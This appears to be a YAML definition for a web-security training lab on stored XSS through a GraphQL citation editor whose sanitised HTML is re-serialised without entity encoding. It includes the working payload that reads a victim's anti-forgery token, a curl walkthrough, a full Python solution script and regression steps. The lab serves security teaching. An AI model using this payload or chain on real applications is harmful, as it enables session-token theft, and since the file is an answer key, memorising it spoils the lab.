@@ -1,0 +1,265 @@
+id: graphql-ins-recognition-report
+order: 78
+title: A recognition report that writes entities back as markup
+category: graphql-api
+technique: mutation
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: insane
+summary: Members nominate colleagues for the monthly recognition award; administrators build a report of the submitted nominations.
+description: |
+  On **Recognition**, members nominate a colleague for the monthly award with a short citation, then submit the
+  nomination. Administrators build the **recognition report** (**Administration › Recognition**) from the submitted
+  nominations, with each citation styled for the report. Formatted citations are sanitised before they are stored.
+
+  This is a chain: find how citations get formatted, get something past the sanitiser that the report turns into
+  markup, and get it into Dana's report.
+
+  **Objective:** read **Dana Whitfield**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Dana builds the recognition report solves the lab; the solution script prints it.
+application:
+  feature: Recognition report (Administration)
+  route: /admin/recognition/[id]
+  method: introspection → GraphQL nominate + formatCitation → POST /recognition/:id/submit (page) → POST /admin/recognition (Build) → GET /admin/recognition/:id
+vulnerable_input:
+  source: GraphQL mutation formatCitation (citation editor, beta; not used by the page)
+  name: html (entity-encoded text the sanitiser keeps)
+output_context: HTML re-serialised by the server (htmlparser2 / dom-serializer) into the report page
+sink: 'reportCitation() in src/routes/recognition.js — DomUtils.getOuterHTML(doc, { encodeEntities: false }); admin/recognition-report.ejs prints it with <%- r.html %>'
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-116
+    name: Improper Encoding or Escaping of Output
+  - id: CWE-174
+    name: Double Decoding of the Same Data
+learning_objectives:
+- Find a beta mutation with introspection and see what its sanitiser keeps.
+- Recognise a parse-and-serialise round trip that decodes entities without encoding them again.
+- Chain a GraphQL step, a page-only submission and an administrator's action.
+prerequisites:
+- Completed "Mutation XSS from a server/browser HTML parser differential".
+- Completed a Very Hard GraphQL API lab.
+accounts:
+  attacker: alex.rivera
+  victim: dana.whitfield
+completion:
+  condition: A dialog opens while Dana views a recognition report she has just built (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: stored
+  victim: dana.whitfield
+  route_pattern: ^/admin/recognition/\d+$
+  victim_steps:
+  - login: victim
+  - goto: /admin/recognition
+  - clickAndWait: '#recognition-build'
+  - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-ins-recognition-report). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "graphql-ins-recognition-report", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/routes/recognition.js
+  region: lab:graphql-ins-recognition-report
+  vulnerable: 'The report parses each citation (entities are decoded), adds its classes, and writes it back with encodeEntities: false "so names keep their accents". Text the sanitiser kept as &lt;img …&gt; is written back as <img …>.'
+  secure: The serialiser encodes text and attribute values, and the report HTML is sanitised again.
+  secure_reference: services/app/src/routes/recognition.js (#region lab:graphql-ins-recognition-report, secure branch)
+  data_flow:
+  - 'Way in: introspection of Mutation lists formatCitation (citation editor, beta); the Recognition page only nominates'
+  - 'Source: nominate(to, citation) → id; formatCitation(id, html: "<p>… &lt;img src=x onerror=…&gt;</p>")'
+  - 'Filter: sanitizeRichText() — the entity-encoded text is text, so it is kept as &lt;…&gt;'
+  - 'Page step: POST /recognition/:id/submit (Submit on the nomination page; no API)'
+  - 'Mutation: Dana selects Build → parseDocument() decodes &lt; to < in the text node → getOuterHTML(doc, {encodeEntities: false}) writes it unencoded'
+  - 'Sink: /admin/recognition/:id prints the report raw'
+  root_cause: |
+    Sanitised HTML is safe only in the form the sanitiser produced. Parsing it and writing it back without encoding
+    turned text into markup after the sanitiser had looked.
+  remediation: |
+    Serialise with entity encoding (the default), or sanitise the final HTML after every transformation, right before
+    it is sent.
+hints:
+- The Recognition page only nominates. Ask the schema what else a nomination can have.
+- The citation editor sanitises HTML. What does it do with text that only looks like a tag?
+- The report adds classes to each citation. How does it write the citation back afterwards?
+solution:
+  payload: <p>Grace ran twelve driver interviews in a week. &lt;img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)&gt;</p>
+  walkthrough: |
+    1. **Way in.** (Requests below use an API key from **Developers** as `$KEY`; the GraphQL explorer at `/graphql` works too.) The Recognition page only nominates. Introspection of `Mutation` lists `formatCitation`:
+       "Citation editor (beta): stores the formatted citation of one of your draft nominations. HTML is sanitised."
+    2. **Key GraphQL step.** Nominate Grace (`mutation { nominate(to: "grace.adeyemi", citation: "Grace ran twelve driver interviews in a week.") { id } }` → id `2`). Format the citation: real markup comes back
+       sanitised (`<p>Grace <img src="x" /></p>`), but entity-encoded text is text and stays as it is:
+       `request.json`:
+       ```json
+       {
+        "query": "mutation F($id: ID!, $html: String!) { formatCitation(id: $id, html: $html) { citationHtml } }",
+        "variables": {
+         "id": "2",
+         "html": "<p>Grace ran twelve driver interviews in a week. &lt;img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)&gt;</p>"
+        }
+       }
+       ```
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" --data @request.json
+       ```
+    3. **Page step.** Open `/recognition/2` and select **Submit** (`POST /recognition/2/submit`); there is no API for it.
+    4. **Victim.** Run the victim simulation: Dana builds the report. The server parses the citation (`&lt;` becomes
+       `<` in the text), adds its classes and writes it back without encoding entities: the image is markup again and
+       the dialog shows Dana's anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """A recognition report that writes entities back as markup: solution script.
+
+    Chain: introspection shows formatCitation (citation editor, beta) -> nominate a colleague, then format the citation:
+    it is sanitised, but text kept as &lt;...&gt; survives -> submit the nomination on its page -> Dana builds the
+    recognition report, which parses citations and writes them back without encoding entities; the script in the
+    victim's browser shows the victim's anti-forgery token."""
+    LAB = 'graphql-ins-recognition-report'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    def gql(session, query, variables=None):
+        """POST one GraphQL request; returns the JSON answer ({data, errors})."""
+        body = {'query': query, **({'variables': variables} if variables else {})}
+        return session.json('POST', '/graphql', body)[2]
+
+
+    def fields_of(session, type_name):
+        """Introspection: the fields (or input fields) of a type, with descriptions."""
+        t = gql(session, '{ __type(name: "%s") { fields { name description } inputFields { name description } } }' % type_name)['data']['__type']
+        return {f['name']: f['description'] for f in (t['fields'] or t['inputFields'] or [])}
+
+    TOKEN_ALERT = "alert(document.querySelector('meta[name=csrf-token]').content)"
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Way in: formatCitation is in the schema; the Recognition page never calls it.')
+    print('  ', fields_of(alex, 'Mutation')['formatCitation'])
+
+    step('2. Nominate Grace (plain citation), then format the citation.')
+    n = gql(alex, 'mutation { nominate(to: "grace.adeyemi", citation: "Grace ran twelve driver interviews in a week.") { id } }')['data']['nominate']['id']
+    FORMAT = 'mutation F($id: ID!, $html: String!) { formatCitation(id: $id, html: $html) { citationHtml } }'
+    print('   markup:', gql(alex, FORMAT, {'id': n, 'html': f'<p>Grace <img src=x onerror={TOKEN_ALERT}></p>'})['data'])
+    html = f'<p>Grace ran twelve driver interviews in a week. &lt;img src=x onerror={TOKEN_ALERT}&gt;</p>'
+    print('   entities:', gql(alex, FORMAT, {'id': n, 'html': html})['data'])
+
+    step('3. Submit the nomination on its page (no API).')
+    alex.page(f'/recognition/{n}')
+    _, url = alex.form(f'/recognition/{n}/submit', {})
+    print('  ', url)
+
+    step('4. Dana builds the recognition report.')
+    hits = run_victim()
+    if hits:
+        print(f"Dana's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /recognition
+  - api:
+      method: POST
+      path: /graphql
+      json:
+        query: 'mutation { nominate(to: "grace.adeyemi", citation: "Grace ran twelve driver interviews in a week.") { id } }'
+  - api:
+      method: POST
+      path: /graphql
+      json:
+        query: 'mutation F($id: ID!, $html: String!) { formatCitation(id: $id, html: $html) { citationHtml } }'
+        variables:
+          id: '2'
+          html: <p>Grace ran twelve driver interviews in a week. &lt;img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)&gt;</p>
+  - goto: /recognition/2
+  - post:
+      path: /recognition/2/submit
+      form: {}
